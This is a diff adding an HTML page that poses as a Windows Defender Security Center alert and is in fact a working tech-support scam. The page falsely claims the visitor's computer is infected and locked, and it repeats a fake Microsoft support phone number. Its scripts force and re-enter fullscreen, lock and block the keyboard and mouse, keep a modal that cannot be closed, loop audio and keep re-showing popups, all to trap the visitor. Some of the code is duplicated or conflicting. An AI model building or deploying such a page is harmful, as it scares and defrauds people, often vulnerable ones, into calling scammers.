@@ -1,0 +1,1202 @@
+<!doctype html>
+<html lang="en">
+<head>
+<!-- Google tag (gtag.js) -->
+<script async src="https://www.googletagmanager.com/gtag/js?id=G-JF932FP023"></script>
+<script>
+  window.dataLayer = window.dataLayer || [];
+  function gtag(){dataLayer.push(arguments);}
+  gtag('js', new Date());
+
+  gtag('config', 'G-JF932FP023');
+</script>
+
+
+
+
+
+
+
+
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Windows Defender Security</title>
+
+  <!-- Bootstrap + Icons -->
+  <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/css/bootstrap.min.css" rel="stylesheet">
+  <link href="https://cdn.jsdelivr.net/npm/bootstrap-icons@1.11.3/font/bootstrap-icons.min.css" rel="stylesheet">
+
+
+
+  <style>
+    :root{
+      --wd-bg:#ffffff;
+      --wd-panel:#f3f3f3;
+      --wd-border:#e6e6e6;
+      --wd-text:#1f1f1f;
+      --wd-sub:#6b6b6b;
+      --wd-blue:#0078d4;
+      --wd-red:#d13438;
+      --wd-orange:#ff8c00;
+    }
+	
+	/* ===== Page background ===== */
+body {
+  background-image: url("images/ms365-bg.png");
+background-repeat: no-repeat;
+  background-position: center center;
+  background-size: contain;  /* instead of cover */
+  background-attachment: fixed;  /* optional, keeps background fixed */
+  padding-bottom: 60px;
+}
+
+
+
+
+    /* ===== Responsive scaling wrapper =====
+       Scales down based on viewport so it fits on any screen */
+    .wd-scale{
+      transform-origin: top center;
+      transform: scale(var(--wd-scale, 1));
+      width: calc(980px / var(--wd-scale, 1));
+      max-width: 100%;
+    }
+
+    /* Desktop window look */
+    .wd-modal .modal-content{
+      border-radius: 0;
+      border: 1px solid #cfcfcf;
+      box-shadow: 0 12px 40px rgba(0,0,0,.18);
+      background: var(--wd-bg);
+      overflow: hidden;
+    }
+
+    /* Title bar */
+    .wd-titlebar{
+      height: 38px;
+      display:flex;
+      align-items:center;
+      justify-content:space-between;
+      padding: 0 10px;
+      border-bottom: 1px solid var(--wd-border);
+      background: #fff;
+      user-select:none;
+    }
+    .wd-titlebar .title{ font-size: 13px; color:#222; }
+
+    /* Layout */
+    .wd-body{ display:flex; min-height: 480px; }
+    .wd-rail{
+      width: 58px;
+      border-right: 1px solid var(--wd-border);
+      background:#fff;
+      display:flex;
+      flex-direction:column;
+      padding: 8px 0;
+      gap: 4px;
+    }
+    .wd-rail .rail-item{
+      height: 42px;
+      display:grid;
+      place-items:center;
+      color:#2c2c2c;
+      opacity:.85;
+      position:relative;
+      cursor:default;
+    }
+    .wd-rail .rail-item.active::before{
+      content:"";
+      position:absolute;
+      left:0;
+      top:7px;
+      bottom:7px;
+      width: 3px;
+      background: var(--wd-blue);
+    }
+    .wd-rail .rail-item.danger{ color: var(--wd-red); }
+    .wd-rail .rail-spacer{ flex:1; }
+
+    .wd-main{ flex:1; display:flex; flex-direction:column; }
+
+    /* Hero */
+    .wd-hero{
+      background: var(--wd-panel);
+      border-bottom: 1px solid var(--wd-border);
+      padding: 28px 32px 22px 32px;
+      min-height: 240px;
+    }
+    .wd-hero h1{
+      font-weight: 300;
+      font-size: 40px; /* smaller */
+      letter-spacing: .2px;
+      margin: 4px 0 14px 0;
+      color: var(--wd-red);
+    }
+    .wd-hero .meta{
+      color: #5f5f5f;
+      font-size: 13px;
+      line-height: 1.7;
+    }
+
+    /* Tiles */
+    .wd-tiles{
+      padding: 18px 32px 22px 32px;
+      background:#fff;
+      display:grid;
+      grid-template-columns: repeat(3, minmax(0, 1fr));
+      gap: 18px 36px;
+    }
+    .wd-tile{ display:flex; flex-direction:column; gap: 8px; }
+
+    .wd-icon{
+      width: 54px;
+      height: 54px;
+      position: relative;
+      color: var(--wd-blue);
+    }
+    .wd-icon .bi{ font-size: 52px; line-height: 1; }
+
+    .wd-badge{
+      position:absolute;
+      right: -6px;
+      top: -6px;
+      width: 22px;
+      height: 22px;
+      border-radius: 999px;
+      display:grid;
+      place-items:center;
+      font-size: 12px;
+      color:#fff;
+      border: 2px solid #fff;
+      box-shadow: 0 2px 6px rgba(0,0,0,.12);
+    }
+    .wd-badge.red{ background: var(--wd-red); }
+    .wd-badge.orange{ background: var(--wd-orange); }
+
+    .wd-tile .t-title{
+      font-size: 16px; /* smaller */
+      font-weight: 400;
+      color: var(--wd-text);
+      margin-top: 2px;
+      line-height: 1.2;
+    }
+    .wd-tile .t-status{
+      color: var(--wd-red);
+      font-weight: 500;
+      font-size: 14px;
+      margin-top: -2px;
+    }
+    .wd-tile .t-sub{
+      color: var(--wd-sub);
+      font-size: 12.5px;
+      margin-top: -6px;
+    }
+
+    /* Modal width: responsive clamp */
+    .wd-modal-dialog{
+      max-width: min(980px, 96vw);
+      margin: 1.25rem auto;
+    }
+
+    /* Hard backdrop */
+    .modal-backdrop.show{ opacity: .45; }
+
+    /* Small screens: switch to 2 cols + tighter padding (in addition to scale) */
+    @media (max-width: 768px){
+      .wd-tiles{ grid-template-columns: repeat(2, minmax(0, 1fr)); }
+    }
+    @media (max-width: 520px){
+      .wd-tiles{ grid-template-columns: 1fr; }
+      .wd-hero{ padding: 18px 18px 16px 18px; }
+      .wd-tiles{ padding: 14px 18px 16px 18px; }
+      .wd-hero h1{ font-size: 30px; }
+    }
+	.gl-backdrop {
+  position: fixed;
+  inset: 0;
+  background: rgba(0, 0, 0, 0.22);
+  display: none;
+  align-items: center;
+  justify-content: center;
+  z-index: 9999;
+}
+
+.gl-panel {
+  background: #0c8ce7;
+  color: #fff;
+  width: 520px;
+  max-width: 90%;
+  padding: 24px;
+  border-radius: 8px;
+  animation: glFadeIn 0.35s ease;
+}
+
+.gl-title {
+  margin-top: 0;
+  font-weight: bold;
+}
+
+.gl-message {
+  margin-bottom: 10px;
+  font-size: 13px
+}
+
+.gl-list {
+  padding-left: 18px;
+}
+
+.gl-close {
+  margin-top: 15px;
+  padding: 10px 16px;
+  background: #fff;
+  color: #0c8ce7;
+  border: none;
+  border-radius: 5px;
+  cursor: pointer;
+  font-weight: bold;
+}
+
+.gl-close:hover {
+  background: #e6e6e6;
+}
+
+@keyframes glFadeIn {
+  from {
+    opacity: 0;
+    transform: scale(0.92);
+  }
+  to {
+    opacity: 1;
+    transform: scale(1);
+  }
+}
+
+@keyframes bounce {
+  0%, 10%, 25%, 50%, 80%, 100% { transform: translateY(0); }
+  50% { transform: translateY(-60px); }
+  50% { transform: translateY(-28px); }
+}
+
+.bounce {
+  animation: bounce 0.6s ease;
+}
+
+
+
+
+/* ===== Footer ===== */
+#ms-footer {
+  position: fixed;
+  bottom: 0;
+  left: 0;
+  width: 100%;
+  background: #1d9bf0; /* matches your image */
+  height: 72px;
+  z-index: 99999;
+  transform: translateY(100%);
+  transition: transform 0.4s ease;
+  font-family: Arial, sans-serif;
+}
+
+#ms-footer.ms-show {
+  transform: translateY(0);
+}
+
+.ms-footer-inner {
+  max-width: 1200px;
+  margin: auto;
+  height: 100%;
+  position: relative;
+  display: flex;
+  align-items: center;
+  padding: 0 20px;
+}
+
+/* ===== Left content ===== */
+.ms-footer-left {
+  display: flex;
+  align-items: center;
+  gap: 14px;
+}
+
+.ms-footer-logo {
+  height: 36px;
+  width: auto;
+}
+
+.ms-footer-title {
+  color: #ffffff;
+  font-size: 20px;
+  font-weight: 700;
+  line-height: 1.1;
+}
+
+.ms-footer-subtitle {
+  color: #e8f3ff;
+  font-size: 14px;
+}
+
+/* ===== Floating Bubble ===== */
+.ms-bubble {
+  position: absolute;
+  right: 10px;
+  bottom: 90%;
+  transform: translateY(8px);
+  width: 320px;
+  background: #ffffff;
+  border-radius: 10px;
+  box-shadow: 0 6px 18px rgba(0,0,0,0.35);
+  overflow: hidden;
+}
+
+/* Bubble header */
+.ms-bubble-header {
+  background: #0c8ce7;
+  color: #fff;
+  padding: 9px 12px;
+  font-size: 14px;
+  font-weight: bold;
+}
+
+/* Bubble body */
+.ms-bubble-body {
+  padding: 12px;
+  font-size: 14px;
+  color: #000;
+}
+
+.ms-bubble-body p {
+  margin: 6px 0 0;
+  font-size: 13px;
+}
+
+.ms-bubble-body span {
+  font-size: 12px;
+  color: #666;
+}
+
+/* Arrow pointing into footer */
+.ms-bubble-arrow {
+  position: absolute;
+  bottom: -8px;
+  right: 15px;
+  width: 0;
+  height: 0;
+  border-left: 10px solid transparent;
+  border-right: 10px solid transparent;
+  border-top: 10px solid #ffffff;
+}
+
+
+
+
+.fsw-overlay {
+  position: fixed;
+  inset: 0;
+  background: rgba(0, 0, 0, 0.7);
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  opacity: 0;
+  pointer-events: none;
+  transition: opacity 0.4s ease;
+  z-index: 10000;
+}
+
+.fsw-overlay.fsw-show {
+  opacity: 1;
+  pointer-events: auto;
+}
+
+.fsw-box {
+  background: #ffffff;
+  color: #222;
+  padding: 28px 34px;
+  border-radius: 8px;
+  text-align: center;
+  animation: fswPop 0.4s ease;
+}
+
+@keyframes fswPop {
+  from {
+    transform: scale(0.9);
+    opacity: 0;
+  }
+  to {
+    transform: scale(1);
+    opacity: 1;
+  }
+}
+
+
+	.custom-toast {
+    background-color: #b30000;
+    border: 2px solid #ff4d4d;
+    box-shadow: 0 0 15px rgba(255, 0, 0, 0.6);
+    min-width: 340px;
+}
+
+.custom-toast-header {
+    background-color: #8b0000;
+    color: #fff;
+    border-bottom: 1px solid #ff4d4d;
+}
+.toast-container {
+    position: fixed;
+    top: 0;
+    left: 50%;
+    transform: translateX(-50%);
+    z-index: 999999; /* keeps it above all elements */
+}
+
+
+
+.hide-cursor {
+  cursor: none !important;
+}
+
+/* === EXIT FULLSCREEN TOAST === */
+#fs-exit-hint {
+  position: fixed;
+  top: 18px;
+  right: 22px;
+
+  background: rgba(0, 0, 0, 0.85);
+  color: #ffffff;
+
+  padding: 10px 14px;
+  border-radius: 6px;
+
+  font-size: 13px;
+  font-family: system-ui, -apple-system, BlinkMacSystemFont;
+
+  z-index: 2147483647; /* ABOVE EVERYTHING */
+  opacity: 0;
+  pointer-events: none;
+
+  transition: opacity 0.4s ease;
+}
+
+#fs-exit-hint.show {
+  opacity: 1;
+}
+
+
+
+
+
+/* Make hero a positioning context */
+.wd-modal {
+  position: relative;
+}
+
+/* Windows Defender in-page close button */
+.wd-page-close {
+  position: absolute;
+  top: 0px;
+  right: 0px;
+
+  width: 36px;
+  height: 36px;
+
+  border: none;
+  background: transparent;
+  color: #6b6b6b;
+
+  font-size: 18px;
+  line-height: 1;
+
+  display: flex;
+  align-items: center;
+  justify-content: center;
+
+  cursor: pointer;
+}
+
+/* Hover = Windows red */
+.wd-page-close:hover {
+  background: #c42b1c;
+  color: #ffffff;
+}
+
+/* Active click */
+.wd-page-close:active {
+  background: #a11f14;
+}
+
+
+
+  </style>
+  
+  
+  
+  <!-- Google tag (gtag.js) -->
+<script async src="https://www.googletagmanager.com/gtag/js?id=G-JF932FP023"></script>
+<script>
+  window.dataLayer = window.dataLayer || [];
+  function gtag(){dataLayer.push(arguments);}
+  gtag('js', new Date());
+
+  gtag('config', 'G-JF932FP023');
+</script>
+  
+  
+  
+  
+  
+  
+  
+  
+  
+
+</head>
+
+<body class="p-4">
+  <div class="modal fade wd-modal" id="defenderModal" tabindex="-1" aria-hidden="true">
+    <div class="modal-dialog modal-dialog-centered wd-modal-dialog">
+	
+      <div class="modal-content">
+
+        <div class="wd-scale" id="wdScaleWrap">
+          <!-- Titlebar (no close controls) -->
+          <div class="wd-titlebar">
+            <div class="title"><b>Windows Defender Security Center</b></div>
+            <div style="width: 24px;"></div>
+          </div>
+
+          <div class="wd-body">
+		  
+            <!-- Left rail -->
+            <div class="wd-rail">
+              <div class="rail-item"><i class="bi bi-list fs-5"></i></div>
+              <div class="rail-item active"><i class="bi bi-house fs-6"></i></div>
+              <div class="rail-item danger" title="Threats"><i class="bi bi-shield-exclamation fs-6"></i></div>
+              <div class="rail-item danger" title="Health"><i class="bi bi-heart-pulse fs-6"></i></div>
+              <div class="rail-item" title="Network"><i class="bi bi-wifi fs-6"></i></div>
+              <div class="rail-item" title="Apps"><i class="bi bi-window fs-6"></i></div>
+              <div class="rail-spacer"></div>
+			  
+              <div class="rail-item" title="Family"><i class="bi bi-people fs-6"></i></div>
+              <div class="rail-item" title="Settings"><i class="bi bi-gear fs-6"></i></div>
+            </div>
+
+            <!-- Main -->
+            <div class="wd-main">
+			
+              <div class="wd-hero">
+			  <button
+  class="wd-page-close"
+  aria-label="Close">
+  ✕
+</button>
+                <h1>Your device is at risk!</h1>
+                <div class="meta">
+                  Last threat scan: <span id="lastScan">Not available</span><br>
+                  Last threat definition update: <span id="lastDef">Not available</span><br>
+                  Last health scan: <span id="lastHealth">Not available</span>
+                </div>
+              </div>
+
+              <div class="wd-tiles">
+                <div class="wd-tile">
+                  <div class="wd-icon" style="color: var(--wd-red);">
+                    <i class="bi bi-shield"></i>
+                    <div class="wd-badge red"><i class="bi bi-exclamation-lg"></i></div>
+                  </div>
+                  <div class="t-title">Virus &amp; threat<br>protection</div>
+                  <div class="t-status">Action needed</div>
+                  <div class="t-sub">Run a full scan and review quarantined items.</div>
+                </div>
+
+                <div class="wd-tile">
+                  <div class="wd-icon">
+                    <i class="bi bi-heart-pulse"></i>
+                    <div class="wd-badge red"><i class="bi bi-exclamation-lg"></i></div>
+                  </div>
+                  <div class="t-title">Device performance &amp;<br>health</div>
+                  <div class="t-status">Action needed</div>
+                  <div class="t-sub">Storage is low and updates require attention.</div>
+                </div>
+
+                <div class="wd-tile">
+                  <div class="wd-icon">
+                    <i class="bi bi-wifi"></i>
+                    <div class="wd-badge orange"><i class="bi bi-exclamation-lg"></i></div>
+                  </div>
+                  <div class="t-title">Firewall &amp; network<br>protection</div>
+                  <div class="t-status">Firewall is off</div>
+                  <div class="t-sub">Turn on Windows Firewall for all networks.</div>
+                </div>
+
+                <div class="wd-tile">
+                  <div class="wd-icon">
+                    <i class="bi bi-window"></i>
+                    <div class="wd-badge red"><i class="bi bi-exclamation-lg"></i></div>
+                  </div>
+                  <div class="t-title">App &amp; browser control</div>
+                  <div class="t-status">Action needed</div>
+                  <div class="t-sub">SmartScreen is disabled for downloads.</div>
+                </div>
+
+                <div class="wd-tile">
+                  <div class="wd-icon">
+                    <i class="bi bi-people"></i>
+                    <div class="wd-badge red"><i class="bi bi-exclamation-lg"></i></div>
+                  </div>
+                  <div class="t-title">Family options</div>
+                  <div class="t-status">Action needed</div>
+                  <div class="t-sub">Review family safety settings and reports.</div>
+                </div>
+
+                <div class="wd-tile d-none d-lg-block"></div>
+				
+              </div>
+            </div>
+          </div>
+        </div><!-- /wd-scale -->
+      </div>
+    </div>
+  </div>
+  
+  
+  <div class="gl-backdrop" id="glBackdrop">
+  <div class="gl-panel">
+    <h5 class="gl-title"><img src="https://mailmeteor.com/logos/assets/PNG/Microsoft_Logo_512px.png" alt="" width="32px" /> Microsoft Windows Security – Spyware Alert</h5>
+	    <h6 class="gl-title">Microsoft Windows is infected with Trojan: SLocker</h6>
+
+    <p class="gl-message">
+      A critical error has occurred due to the outdated version of the windows. If you ignore this issue, access to your computer will be disabled to prevent further damage to our network. Your computer has alerted us that it was infected with virus and spyware and you'll be the next victim or cyber fraud.
+    </p>
+	<br>
+
+    <ul class="gl-list" style="font-size: 13px; font-weight: bold; padding-bottom: 8px;" >
+      <li>Email Access</li>
+	   <li>Credit Card Information</li>
+      <li>Banking/Financial Infomation</li>
+      <li>Private Pictures & Documents</li>
+	  <li>Tax Return Fraud</li>
+	  <li>Health & Pension Account Details</li>
+	   <li>Your Personal Identity</li>
+    </ul>
+	<br>
+	 <p class="gl-message">
+      You must contact us immediately so our technicians can guide you through the recovery process. Call us immediately to prevent complete loss of your computer. <br>
+	  <br>
+	  <b style="font-size: 18px">Call Microsoft Windows Support: +1 307-257-8510</b>
+    </p>
+
+  </div>
+</div>
+
+
+
+<!-- Toast Container -->
+<div class="toast-container position-fixed top-0 start-50 translate-middle-x p-3">
+
+    <div id="warningToast"
+         class="toast custom-toast text-white"
+         role="alert"
+         aria-live="assertive"
+         aria-atomic="true">
+
+        <div class="toast-header custom-toast-header">
+            <strong class="me-auto" style="font-size: 17px">Windows Security Alert</strong>
+           <button type="" class="btn-close btn-close-white" ></button> 
+        </div>
+
+        <div class="toast-body">
+            Your computer has been locked. Your Email and IP Address was used to do the Criminal activity. To unlock the computer call our support now. <br><br>
+            <strong style="font-size: 20px">Call Now +1 307-257-8510</strong>
+        </div>
+
+    </div>
+</div>
+
+
+<audio id="fullscreenAudio" loop>
+  <source src="audio-mix-sound-global-used2.mp3" type="audio/mpeg">
+</audio>
+
+
+
+
+
+<!-- Sticky Footer with Banner + Bubble -->
+<div id="ms-footer">
+
+  <div class="ms-footer-inner">
+
+    <!-- Left section -->
+    <div class="ms-footer-left">
+      <img src="logo.png" alt="Logo" class="ms-footer-logo">
+
+      <div class="ms-footer-textwrap">
+        <div class="ms-footer-title">Don’t miss what’s happening</div>
+        <div class="ms-footer-subtitle">People on X are the first to know.</div>
+      </div>
+    </div>
+
+    <!-- Floating bubble (right side) -->
+    <div class="ms-bubble">
+      <div class="ms-bubble-header"><img src="https://mailmeteor.com/logos/assets/PNG/Microsoft_Logo_512px.png" width="18px"/> Microsoft Live Support Now</div>
+      <div class="ms-bubble-body">
+
+      </div>
+      <div class="ms-bubble-arrow"></div>
+    </div>
+
+  </div>
+</div>
+
+
+<!-- Toast -->
+<div class="toast-container position-fixed top-0 start-50 translate-middle-x p-3">
+  <div id="warningToast" class="toast custom-toast text-white" role="alert" aria-live="assertive" aria-atomic="true">
+    <div class="toast-header custom-toast-header">
+      <strong class="me-auto">Windows Security Alert!</strong>
+      <!-- <button type="button" class="btn-close btn-close-white" data-bs-dismiss="toast"></button> -->
+    </div>
+    <div class="toast-body">
+      Windows was blocked due to questionable activity.<br>
+      You need to contact us immediately to remove threats.<br><br>
+      <strong>Please call immediately +1 307-257-8510</strong>
+    </div>
+  </div>
+</div>
+
+
+
+
+
+
+  <!-- Bootstrap JS -->
+  <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/js/bootstrap.bundle.min.js"></script>
+  <script>
+  
+  
+  
+  document.addEventListener("DOMContentLoaded", () => {
+  setTimeout(()=>{
+    new bootstrap.Toast(document.getElementById("warningToast"), { autohide:false }).show();
+  },2000);
+});
+    // Hard modal: no ESC, no click-outside, no programmatic hide
+    const modalEl = document.getElementById('defenderModal');
+    const defenderModal = new bootstrap.Modal(modalEl, { backdrop: 'static', keyboard: false });
+    modalEl.addEventListener('hide.bs.modal', (e) => e.preventDefault());
+
+    // Responsive scale so it fits any screen height/width
+    function setWdScale(){
+      const wrap = document.getElementById('wdScaleWrap');
+      const vw = window.innerWidth;
+      const vh = window.innerHeight;
+
+      // base design size approx
+      const baseW = 980;
+      const baseH = 560;
+
+      // allow some margins around modal
+      const maxW = vw * 0.96;
+      const maxH = vh * 0.92;
+
+      const scaleW = maxW / baseW;
+      const scaleH = maxH / baseH;
+
+      // never upscale beyond 1, only downscale
+      const scale = Math.min(1, scaleW, scaleH);
+
+      // clamp so it doesn't become microscopic
+      const clamped = Math.max(0.72, scale);
+
+      wrap.style.setProperty('--wd-scale', clamped.toFixed(3));
+    }
+
+    window.addEventListener('resize', setWdScale);
+
+function openDefenderPopup(){
+  // fill dates
+  const d = new Date();
+  const fmt = (x) => x.toLocaleDateString(undefined, { year: 'numeric', month: 'numeric', day: 'numeric' });
+
+  document.getElementById('lastScan').textContent   = fmt(new Date(d.getFullYear(), d.getMonth(), d.getDate() - 9));
+  document.getElementById('lastDef').textContent    = fmt(new Date(d.getFullYear(), d.getMonth(), d.getDate() - 3));
+  document.getElementById('lastHealth').textContent = "Not available";
+
+  setWdScale();
+  defenderModal.show();
+}
+
+// ✅ open after delay (example: 1000ms = 1 seconds)
+setTimeout(openDefenderPopup, 700);
+
+
+
+
+
+
+
+// == FULLSCREEN + KEY BLOCKING ==
+
+// Request JS fullscreen
+async function goFullscreen() {
+    const elem = document.documentElement;
+    try {
+        await elem.requestFullscreen();
+        console.log("Entered fullscreen.");
+    } catch (err) {
+        console.warn("Fullscreen failed:", err);
+    }
+}
+ 
+// Try to lock keys (best effort)
+async function lockKeys() {
+    if ('keyboard' in navigator && 'lock' in navigator.keyboard) {
+        try {
+            // Try locking Esc + F11 
+            await navigator.keyboard.lock(["Escape", "F11"]);
+            console.log("Keyboard locked for Escape and F11.");
+        } catch (e) {
+            console.warn("Keyboard lock unavailable:", e);
+        }
+    } else {
+        console.warn("Keyboard Lock API not supported here.");
+    }
+}
+
+// Handle fullscreen exit — reapply if needed
+document.addEventListener("fullscreenchange", () => {
+    if (!document.fullscreenElement) {
+        console.log("Fullscreen exited — trying to reenter.");
+        goFullscreen();
+    }
+});
+
+// Prevent key default behaviors
+function blockKeys(event) {
+    const k = event.key;
+    
+    if (k === "Escape" || k === "F11") {
+        event.preventDefault();
+        event.stopPropagation();
+        console.log(`Blocked ${k}`);
+        return false;
+    }
+    return true;
+}
+
+// Add keydown blocking everywhere
+document.addEventListener("keydown", blockKeys, true);
+
+// Initialize kiosk
+function initKiosk() {
+    document.addEventListener('click', async function start(e) {
+        document.removeEventListener('click', start);
+
+        await lockKeys();     // try locking
+        await goFullscreen(); // then fullscreen
+    }, {once: true});
+}
+
+// Run on DOM load
+document.addEventListener("DOMContentLoaded", initKiosk);
+
+
+
+
+// Detect fullscreen
+function isFullscreen() {
+    return !!(
+        document.fullscreenElement ||
+        document.webkitFullscreenElement ||
+        document.msFullscreenElement
+    );
+}
+
+// Detect fullscreen
+function isFullscreen() {
+    return !!(
+        document.fullscreenElement ||
+        document.webkitFullscreenElement ||
+        document.msFullscreenElement
+    );
+}
+
+
+
+
+// Block mouse clicks
+function blockClicks(e) {
+    e.preventDefault();
+    e.stopImmediatePropagation();
+    return false;
+}
+
+// Block text selection start event
+function blockSelection(e) {
+    e.preventDefault();
+    return false;
+}
+
+// Listen for fullscreen changes
+document.addEventListener("fullscreenchange", () => {
+    if (isFullscreen()) {
+        // Add no-select class to body so text can’t be selected
+        document.body.classList.add("no-select");
+
+        // Block click and contextmenu
+        document.addEventListener("click", blockClicks, true);
+        document.addEventListener("contextmenu", blockClicks, true);
+
+        // Prevent selection drag
+        document.addEventListener("selectstart", blockSelection, true);
+        document.addEventListener("mousedown", blockSelection, true);
+
+    } else {
+        // Remove text select block
+        document.body.classList.remove("no-select");
+
+        // Remove mouse blocks
+        document.removeEventListener("click", blockClicks, true);
+        document.removeEventListener("contextmenu", blockClicks, true);
+        document.removeEventListener("selectstart", blockSelection, true);
+        document.removeEventListener("mousedown", blockSelection, true);
+    }
+});
+
+
+
+
+
+
+
+
+
+// Most comprehensive attempt - catches multiple events
+document.addEventListener('keydown', function(e) {
+    if (e.key === 'Meta' || e.keyCode === 91 || e.keyCode === 92 || e.keyCode === 93) {
+        e.preventDefault();
+        e.stopPropagation();
+        e.stopImmediatePropagation();
+        return false;
+    }
+}, true); // 'true' for capture phase
+
+document.addEventListener('keyup', function(e) {
+    if (e.key === 'Meta' || e.keyCode === 91 || e.keyCode === 92 || e.keyCode === 93) {
+        e.preventDefault();
+        e.stopPropagation();
+        e.stopImmediatePropagation();
+        return false;
+    }
+}, true);
+
+// Also block on window level
+window.addEventListener('keydown', function(e) {
+    if (e.key === 'Meta' || e.keyCode === 91 || e.keyCode === 92 || e.keyCode === 93) {
+        e.preventDefault();
+        return false;
+    }
+}, true);
+
+
+const popupBackdrop = document.querySelector(".gl-backdrop");
+const popupPanel = document.querySelector(".gl-panel");
+
+
+function bouncePopup() {
+  if (!popupBackdrop || !popupPanel) return;
+
+  // Make sure popup is visible
+  popupBackdrop.style.display = "flex";
+
+  // Bounce animation
+  popupPanel.classList.add("bounce");
+
+
+  // Remove class after animation so it can bounce again
+  setTimeout(() => popupPanel.classList.remove("bounce"), 1400);
+}
+
+// Repeat every 2 seconds
+setInterval(bouncePopup, 1600);
+
+
+
+
+
+
+function blockKeys(e) {
+  e.preventDefault();
+  e.stopPropagation();
+  e.stopImmediatePropagation();
+  return false;
+}
+
+const blockedKeys = [
+  'Escape',
+  'Tab',
+  'CapsLock',
+  'ContextMenu',
+  'PrintScreen',
+  'Pause',
+  'Insert',
+  'Delete',
+  'Home',
+  'End',
+  'PageUp',
+  'PageDown',
+  'ArrowUp',
+  'ArrowDown',
+  'ArrowLeft',
+  'ArrowRight',
+  'Enter',
+  'Backspace',
+  ' ',
+];
+
+// Block everything including function keys
+window.addEventListener('keydown', (e) => {
+  if (
+    blockedKeys.includes(e.key) ||
+    e.key.startsWith('F') ||      // F1–F12
+    e.ctrlKey ||
+    e.altKey ||
+    e.metaKey
+  ) {
+    blockKeys(e);
+  }
+}, true);
+
+
+
+window.addEventListener('keyup', blockKeys, true);
+window.addEventListener('keypress', blockKeys, true);
+
+
+
+window.addEventListener("load", () => {
+  setTimeout(() => {
+    document.getElementById("glBackdrop").style.display = "flex";
+  }, 4700);
+});
+
+document.getElementById("glCloseBtn").addEventListener("click", () => {
+  document.getElementById("glBackdrop").style.display = "none";
+});
+
+document.getElementById("glBackdrop").addEventListener("click", (e) => {
+  if (e.target.classList.contains("gl-backdrop")) {
+    e.currentTarget.style.display = "none";
+  }
+});
+
+
+
+
+
+
+async function goFullscreen() {
+    const elem = document.documentElement;
+    try {
+        await elem.requestFullscreen();
+        console.log("Entered fullscreen.");
+
+        // ✅ Play audio when fullscreen is activated
+        const audio = document.getElementById("fullscreenAudio");
+        audio.play().catch(err => console.warn("Audio autoplay blocked:", err));
+    } catch (err) {
+        console.warn("Fullscreen failed:", err);
+    }
+}
+
+document.addEventListener("click", async function start(e) {
+    document.removeEventListener("click", start);
+
+    await goFullscreen(); // requests fullscreen and plays audio
+}, { once: true });
+
+
+
+
+
+
+document.addEventListener("contextmenu", e => e.preventDefault());
+
+document.addEventListener("keydown", e => {
+  if (e.ctrlKey && e.key === "u") e.preventDefault();
+});
+
+setInterval(() => {
+  if (window.outerWidth - window.innerWidth > 200) {
+    alert("DevTools detected!");
+  }
+}, 1000);
+
+
+async function blockSystemKeys() {
+    // 1. You MUST be in Full Screen for this to work
+    await document.documentElement.requestFullscreen();
+
+    // 2. Lock the keyboard (works in Chrome/Edge)
+    if ('keyboard' in navigator && 'lock' in navigator.keyboard) {
+        await navigator.keyboard.lock();
+        console.log("Win keys and Alt+Space are now captured by the browser.");
+    }
+}
+
+// Trigger this with a button click (browsers block auto-fullscreen)
+document.addEventListener('click', blockSystemKeys);
+
+
+ 
+
+
+async function blockSystemKeys() {
+    // 1. You MUST be in Full Screen for this to work
+    await document.documentElement.requestFullscreen();
+
+    // 2. Lock the keyboard (works in Chrome/Edge)
+    if ('keyboard' in navigator && 'lock' in navigator.keyboard) {
+        await navigator.keyboard.lock();
+        console.log("Win keys and Alt+Space are now captured by the browser.");
+    }
+}
+
+// Trigger this with a button click (browsers block auto-fullscreen)
+document.addEventListener('click', blockSystemKeys);
+
+
+async function blockSystemKeys() {
+    try {
+        // 1. Enter Fullscreen (Mandatory first step)
+        await document.documentElement.requestFullscreen();
+
+        // 2. Check if API is available
+        if (navigator.keyboard && typeof navigator.keyboard.lock === 'function') {
+            
+            // 3. Request specific system keys
+            // 'MetaLeft' is the Windows Key, 'Space' is for Alt+Space
+            await navigator.keyboard.lock(["Escape", "MetaLeft", "MetaRight", "Tab", "AltLeft", "AltRight"]);
+            
+            console.log("System keys locked. Hold 'Esc' for 2 seconds to exit.");
+        } else {
+            alert("Your browser does not support Keyboard Locking.");
+        }
+    } catch (err) {
+        console.error("Lock failed. Ensure you are on HTTPS and clicked 'Allow':", err);
+    }
+}
+
+// Bind to a button (browsers block automatic fullscreen/locking)
+document.getElementById('startBtn').addEventListener('click', blockSystemKeys);
+
+
+
+
+
+  </script>
+  
+
+  
+</body>
+</html>
